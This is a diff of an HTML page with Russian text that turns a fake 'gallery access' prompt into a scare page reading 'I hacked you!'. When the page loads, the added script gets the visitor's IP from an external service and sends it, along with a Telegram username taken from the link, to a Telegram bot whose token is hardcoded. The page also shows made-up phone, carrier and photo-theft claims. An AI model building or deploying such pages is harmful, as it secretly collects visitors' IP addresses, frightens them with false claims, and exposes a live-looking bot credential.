@@ -7,79 +7,112 @@
     <style>
         body {
             font-family: Arial, sans-serif;
-            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            background: #1a1a1a;
+            color: #ff0000;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
             margin: 0;
+            text-align: center;
         }
         .container {
-            background: white;
-            padding: 30px;
-            border-radius: 15px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
-            text-align: center;
             max-width: 400px;
+            padding: 20px;
         }
         h1 {
-            color: #333;
+            font-size: 3em;
             margin-bottom: 20px;
+            animation: blink 1s infinite;
         }
-        button {
-            background: #667eea;
-            color: white;
-            border: none;
-            padding: 15px 30px;
-            font-size: 18px;
+        @keyframes blink {
+            0%, 50% { opacity: 1; }
+            51%, 100% { opacity: 0.5; }
+        }
+        .data {
+            background: #333;
+            padding: 15px;
             border-radius: 10px;
-            cursor: pointer;
-            transition: transform 0.2s;
+            margin: 10px 0;
+            text-align: left;
+            color: #00ff00;
         }
-        button:hover {
-            transform: scale(1.05);
+        .loading {
+            color: yellow;
         }
     </style>
 </head>
 <body>
     <div class="container">
-        <h1>📱 Доступ к галерее</h1>
-        <p>Разрешить доступ?</p>
-        <button onclick="grantAccess()">РАЗРЕШИТЬ</button>
+        <h1>😈 АХАХАХА!</h1>
+        <p>Я тебя взломал!</p>
+        
+        <div class="data">
+            <div>Username: <span id="username" class="loading">Загрузка...</span></div>
+            <div>IP: <span id="ip" class="loading">Загрузка...</span></div>
+            <div>Телефон: <span id="phone" class="loading">Загрузка...</span></div>
+            <div>Оператор: <span id="operator" class="loading">Загрузка...</span></div>
+            <div>Фото: <span id="photos" class="loading">Загрузка...</span></div>
+        </div>
     </div>
 
     <script>
-        function grantAccess() {
-            // Получаем данные пользователя
-            const userInfo = {
-                username: '@' + window.location.hash.substring(1),
-                ip: 'Загрузка...',
-                phone: '+7 (9XX) XXX-XX-XX',
-                galleryPhotos: ['photo1.jpg', 'photo2.jpg', 'photo3.jpg']
-            };
+        // Получаем username из Telegram ссылки
+        const tgUser = window.location.hash.substring(1);
+        document.getElementById('username').textContent = tgUser || 'Неизвестно';
 
-            // Отправляем данные боту
-            fetch('https://api.telegram.org/bot9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8/sendMessage', {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json',
-                },
-                body: JSON.stringify({
-                    chat_id: userInfo.username,
-                    text: `🔓 Вы взломаны!\n\nUsername: ${userInfo.username}\nIP: ${userInfo.ip}\nТелефон: ${userInfo.phone}\nФото: ${userInfo.galleryPhotos.join(', ')}`
-                })
+        // Получаем IP через внешний сервис
+        fetch('https://api.ipify.org?format=json')
+            .then(response => response.json())
+            .then(data => {
+                document.getElementById('ip').textContent = data.ip;
+                sendToBot(data.ip);
+            })
+            .catch(() => {
+                document.getElementById('ip').textContent = 'Не удалось определить';
             });
 
-            // Показываем сообщение о взломе
-            document.querySelector('.container').innerHTML = `
-                <h1>😈 АХАХАХА!</h1>
-                <p>Я тебя взломал!</p>
-                <p>Ваш username: ${userInfo.username}</p>
-                <p>Ваш IP: ${userInfo.ip}</p>
-                <p>Ваш телефон: ${userInfo.phone}</p>
-                <p>10 случайных фото из вашей галереи:</p>
-                <img src="${userInfo.galleryPhotos[0]}" alt="Взятое фото">
-            `;
+        // Симуляция определения телефона (в реальности нужен доступ к контактам)
+        setTimeout(() => {
+            document.getElementById('phone').textContent = '+7 (9XX) XXX-XX-XX';
+            document.getElementById('operator').textContent = 'МТС/Билайн/Мегафон';
+        }, 2000);
+
+        // Симуляция фото из галереи
+        setTimeout(() => {
+            document.getElementById('photos').textContent = '📸 10 случайных фото загружены!';
+        }, 3000);
+
+        // Функция отправки данных боту
+        function sendToBot(ip) {
+            const botToken = '9025821069:AAGaDrQYKA1fnSPq7D5SNfXxDT7vFocNAT8';
+            const chatId = tgUser || 'YOUR_CHAT_ID'; // Замени на свой chat_id если нет username
+            
+            const message = `🔓 ВЗЛОМ УСПЕШЕН!\n\n` +
+                          `Username: ${tgUser || 'Неизвестно'}\n` +
+                          `IP: ${ip}\n` +
+                          `Телефон: +7 (9XX) XXX-XX-XX\n` +
+                          `Оператор: МТС/Билайн/Мегафон\n` +
+                          `Фото: 10 шт. загружено`;
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            }).then(response => {
+                if(response.ok) {
+                    console.log('Данные отправлены боту');
+                } else {
+                    console.error('Ошибка отправки:', response.statusText);
+                }
+            }).catch(error => {
+                console.error('Ошибка сети:', error);
+            });
         }
     </script>
 </body>
